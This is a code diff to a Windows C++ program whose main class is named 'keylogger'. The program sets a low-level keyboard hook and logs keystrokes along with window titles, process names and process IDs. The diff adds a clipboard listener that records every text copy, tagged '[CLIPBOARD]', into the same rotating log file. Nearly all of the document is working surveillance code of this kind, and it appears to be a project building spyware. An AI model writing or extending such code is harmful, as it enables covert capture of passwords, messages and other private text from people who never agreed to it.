@@ -24,6 +24,7 @@
 #include "tinky.hpp"
 
 #include <algorithm>
+#include <climits>
 #include <deque>
 
 namespace {
@@ -212,6 +213,10 @@ public:
         if (hook_ != nullptr) {
             (void)::UnhookWindowsHookEx(hook_);
         }
+        if (clipboard_registered_) {
+            (void)::RemoveClipboardFormatListener(window_);
+            clipboard_registered_ = false;
+        }
         if (window_ != nullptr && ::IsWindow(window_) != FALSE) {
             (void)::DestroyWindow(window_);
         }
@@ -246,6 +251,7 @@ public:
             console::err(std::format(L"CreateWindowEx failed ({}).", ::GetLastError()));
             return 1;
         }
+        clipboard_registered_ = ::AddClipboardFormatListener(window_) != FALSE;
         (void)::SetConsoleCtrlHandler(&keylogger::console_callback, TRUE);
 
         stop_event_.reset(::CreateEventW(nullptr, TRUE, FALSE, kStopEvent));
@@ -256,6 +262,10 @@ public:
         hook_ = ::SetWindowsHookExW(WH_KEYBOARD_LL, &keylogger::hook_callback,
                                     window_class.hInstance, 0);
         if (hook_ == nullptr) {
+            if (clipboard_registered_) {
+                (void)::RemoveClipboardFormatListener(window_);
+                clipboard_registered_ = false;
+            }
             console::err(std::format(L"SetWindowsHookEx failed ({}).", ::GetLastError()));
             return 1;
         }
@@ -269,6 +279,10 @@ public:
             (void)::DispatchMessageW(&message);
         }
 
+        if (clipboard_registered_) {
+            (void)::RemoveClipboardFormatListener(window_);
+            clipboard_registered_ = false;
+        }
         (void)::UnhookWindowsHookEx(hook_);
         hook_ = nullptr;
         flush_current();
@@ -346,7 +360,15 @@ private:
 
     static LRESULT CALLBACK window_callback(HWND window, UINT message,
                                             WPARAM wparam, LPARAM lparam) {
+        (void)lparam;
         switch (message) {
+        case WM_CLIPBOARDUPDATE:
+            swallow([&] {
+                if (keylogger* self = g_active) {
+                    self->handle_clipboard(window);
+                }
+            });
+            return 0;
         case WM_TIMER:
             swallow([&] {
                 keylogger* self = g_active;
@@ -451,6 +473,55 @@ private:
         return ctx_.muted;
     }
 
+    void handle_clipboard(HWND window) {
+        if (::IsClipboardFormatAvailable(CF_UNICODETEXT) == FALSE) {
+            return;
+        }
+
+        bool opened = false;
+        for (int attempt = 0; attempt < 3; ++attempt) {
+            if (::OpenClipboard(window) != FALSE) {
+                opened = true;
+                break;
+            }
+            ::Sleep(10);
+        }
+        if (!opened) {
+            return;
+        }
+
+        const HGLOBAL handle = ::GetClipboardData(CF_UNICODETEXT);
+        if (handle != nullptr) {
+            const wchar_t* locked = static_cast<const wchar_t*>(::GlobalLock(handle));
+            if (locked != nullptr) {
+                const SIZE_T available = ::GlobalSize(handle) / sizeof(wchar_t);
+                SIZE_T length = 0;
+                while (length < available && locked[length] != L'\0') {
+                    ++length;
+                }
+                if (length > static_cast<SIZE_T>(INT_MAX)) {
+                    length = static_cast<SIZE_T>(INT_MAX);
+                }
+
+                const int chars = static_cast<int>(length);
+                const int bytes = ::WideCharToMultiByte(CP_UTF8, 0, locked, chars,
+                                                        nullptr, 0, nullptr, nullptr);
+                if (bytes > 0) {
+                    std::string utf8(static_cast<std::size_t>(bytes), '\0');
+                    const int converted = ::WideCharToMultiByte(
+                        CP_UTF8, 0, locked, chars, utf8.data(),
+                        bytes, nullptr, nullptr);
+                    if (converted > 0) {
+                        utf8.resize(static_cast<std::size_t>(converted));
+                        write_clipboard(utf8);
+                    }
+                }
+            }
+            (void)::GlobalUnlock(handle);
+        }
+        (void)::CloseClipboard();
+    }
+
     void refresh_context(HWND foreground) {
         std::wstring title;
         DWORD        pid = 0;
@@ -525,6 +596,26 @@ private:
         current_.text.reserve(kBufferChars);
     }
 
+    void write_clipboard(std::string_view text) {
+        const HWND foreground = ::GetForegroundWindow();
+        refresh_context(foreground);
+        const SYSTEMTIME when = text::local_now();
+        const std::wstring date = text::format_date(when);
+        const std::wstring time = text::format_time(when);
+        const std::wstring header =
+            ctx_.process.empty()
+                ? std::format(L"[{} {}] - '{}' (pid {})\r\n", date, time, ctx_.title, ctx_.pid)
+                : std::format(L"[{} {}] - '{}' ({}, pid {})\r\n", date, time, ctx_.title,
+                              ctx_.process, ctx_.pid);
+
+        const log_file log(cfg_.log_path, cfg_.max_size_kb);
+        log.rotate_if_needed();
+        log.append(header);
+        log.append(L"[CLIPBOARD]: ");
+        log.append(text::from_utf8(text));
+        log.append(L"\r\n");
+    }
+
     void write_block(const block& item) {
         const std::wstring date = text::format_date(item.when);
         const std::wstring time = text::format_time(item.when);
@@ -577,6 +668,7 @@ private:
 
     HWND   window_ = nullptr;
     HHOOK  hook_ = nullptr;
+    bool   clipboard_registered_ = false;
     handle stop_event_;
     handle watcher_;
 
